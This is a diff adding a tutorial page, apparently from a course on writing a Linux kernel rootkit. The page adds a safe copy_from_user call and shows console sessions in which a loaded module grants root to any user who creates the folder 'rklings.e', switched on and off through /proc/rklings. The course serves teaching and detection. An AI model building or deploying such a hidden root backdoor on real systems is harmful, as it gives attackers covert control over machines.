@@ -1,0 +1,136 @@
+---
+title: Copying from a program
+description: Copy an order from a program's memory, and turn the escalation on and off with it.
+---
+
+import Call from '../../../../components/Call.astro';
+import CopyByte from '../../../../components/diagrams/CopyByte.astro';
+import Next from '../../../../components/Next.astro';
+
+On the last page, SMAP stopped our module when it read a byte from `tee`. To read it, the kernel has to switch this protection off for a moment. It also has to check the address first, because the program chose it. A program could give us an address in the kernel's own memory, which it isn't allowed to read itself, and the processor wouldn't stop our code there.
+
+The kernel has a function that does both:
+
+<CopyByte />
+
+## Copying one byte
+
+In `rk_write`, replace the line that crashed. The function comes from another header, so include that too:
+
+```c title="proc.c" ins={1,9-10} del={8}
+#include <linux/uaccess.h>
+
+…
+	char command;
+
+	if (count == 0)
+		return -EINVAL;
+	command = *text;
+	if (copy_from_user(&command, text, 1))
+		return -EFAULT;
+```
+
+<Call
+	name="copy_from_user"
+	does="Copies bytes from user space into the memory of the kernel."
+	header="linux/uaccess.h"
+	code={'if (copy_from_user(`&command`, `text`, `1`))\n\treturn -EFAULT;'}
+	args={[
+		{ name: 'destination', text: 'The address of our own variable.' },
+		{ name: 'source', text: 'The address in user space that the program gave us.' },
+		{ name: 'size in bytes', text: 'We only need the first byte.' },
+	]}
+	returns="The number of bytes that it couldn't copy, so 0 means success."
+	source={{
+		snippet: 'copy_from_user',
+		note: 'Before the copy, it makes sure that the address can\'t lead into the memory of the kernel. Without this check, a program could give us any address in the kernel and have us read it.',
+		mark: ['mask_user_address(from)', 'access_ok(from, n)', 'raw_copy_from_user(to, from, n)'],
+	}}
+/>
+
+If it couldn't copy the byte, we return `-EFAULT`, the error code for a bad address.
+
+`text` is marked with `__user`, which says that the address comes from a program. The compiler ignores this mark, so it didn't warn us. It's there for tools that check the code of the kernel, and for the people who read it. Always copy from an address with this mark, and never use it directly.
+
+The program also chose `count`. We always copy one byte, because `command` only has room for one. If we copied `count` bytes, a long text would overwrite the memory behind it.
+
+## Turning the escalation off
+
+The module gives root to anyone who creates the folder `rklings.e`, but only while it's active. Build it, load it, and try the folder as `alice`. The module starts active, so she becomes root.
+
+If you went back to the snapshot, first create her again with `useradd -m -s /bin/bash alice`.
+
+```console
+# cd /root/code/rklings
+# make
+# insmod ./rklings.ko
+# su alice
+alice$ cd /tmp
+alice$ mkdir rklings.e
+alice$ id
+uid=0(root) gid=0(root) groups=0(root)
+alice$ rmdir rklings.e
+alice$ exit
+```
+
+Now send the order that turns the escalation off, and read the file back:
+
+```console
+# echo 0 > /proc/rklings
+# cat /proc/rklings
+active=0
+```
+
+Try the same folder again. This time nothing happens, because the handler checks the state first, and the state is off:
+
+```console
+# su alice
+alice$ cd /tmp
+alice$ mkdir rklings.e
+alice$ id
+uid=1001(alice) gid=1001(alice) groups=1001(alice)
+alice$ rmdir rklings.e
+alice$ exit
+```
+
+`alice` is still an ordinary user, although the module is loaded and its probe is in place.
+
+Turn it on again:
+
+```console
+# echo 1 > /proc/rklings
+# su alice
+alice$ cd /tmp
+alice$ mkdir rklings.e
+alice$ id
+uid=0(root) gid=0(root) groups=0(root)
+alice$ rmdir rklings.e
+alice$ exit
+```
+
+`alice` is root again. We changed the state of the running module by writing to its file, so we didn't have to load it again.
+
+An unknown order is refused, and changes nothing:
+
+```console
+# echo x > /proc/rklings
+-bash: echo: write error: Invalid argument
+# cat /proc/rklings
+active=1
+```
+
+The module is still loaded and active. Remove it before the next page:
+
+```console
+# rmmod rklings
+```
+
+## Further reading
+
+- The kernel documentation on [the memory of programs](https://docs.kernel.org/core-api/mm-api.html#user-space-memory-access) lists the functions that copy to and from it.
+
+<Next question="Could a defender find this file on a computer they don't know?" href="/foundations/talking-to-user-space/finding-the-file/" page="4.5 Finding the file">
+
+The file turns the escalation on and off. It's easy for us to use, which also means it's easy to find.
+
+</Next>
